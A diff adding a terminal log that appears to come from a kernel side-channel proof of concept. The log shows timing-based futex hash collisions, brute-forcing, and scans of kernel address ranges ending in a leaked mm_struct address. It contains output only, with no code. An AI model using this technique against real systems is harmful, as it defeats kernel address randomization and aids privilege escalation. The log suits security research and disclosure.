@@ -1,0 +1,32 @@
+[33m[*] [0mparameters cpu (16) mm_struct sz (3c0) mm slab order (3) thread cnt (8) collisions (8) mte disabled
+[33m[*] [0mstart finding collisisons (threshold >= 250 ticks)
+[33m[*] [0mtarget    000000717e5f20c8 (offset=c8)
+[33m[*] [0m  000000617e8f10c8 (verified 3/3, 566 ticks)
+[33m[*] [0m  000000617f0840c8 (verified 3/3, 567 ticks)
+[33m[*] [0m  000000617f6cc0c8 (verified 3/3, 564 ticks)
+[33m[*] [0m  000000617fcc70c8 (verified 3/3, 565 ticks)
+[33m[*] [0m  000000617fd810c8 (verified 3/3, 566 ticks)
+[33m[*] [0m  00000061805d40c8 (verified 3/3, 566 ticks)
+[33m[*] [0m  000000618088d0c8 (verified 3/3, 565 ticks)
+[33m[*] [0mfound 7 collisisons
+[33m[*] [0mstart bruteforcing with 8 collisions:
+[33m[*] [0m  futex_addrs[0] = 000000717e5f20c8
+[33m[*] [0m  futex_addrs[1] = 000000617e8f10c8
+[33m[*] [0m  futex_addrs[2] = 000000617f0840c8
+[33m[*] [0m  futex_addrs[3] = 000000617f6cc0c8
+[33m[*] [0m  futex_addrs[4] = 000000617fcc70c8
+[33m[*] [0m  futex_addrs[5] = 000000617fd810c8
+[33m[*] [0m  futex_addrs[6] = 00000061805d40c8
+[33m[*] [0m  futex_addrs[7] = 000000618088d0c8
+[33m[*] [0m[  3] start finding mm_struct [ffffffd7c0000000-ffffffe000000000]
+[33m[*] [0m[  7] start finding mm_struct [fffffff7c0000000-ffffffffc0000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffffefc0000000-fffffff800000000]
+[33m[*] [0m[  0] start finding mm_struct [ffffffc000000000-ffffffc800000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffffc7c0000000-ffffffd000000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffffdfc0000000-ffffffe800000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffffcfc0000000-ffffffd800000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffffe7c0000000-fffffff000000000]
+[+] mm=ffffffdc8145b0c0
+[*] predicted colliding addr=000000617e8f10c8 bucket=1999
+[*] measure(target)=25 measure(predicted)=460
+[*] model bucket(E)=725 measure(E)=0
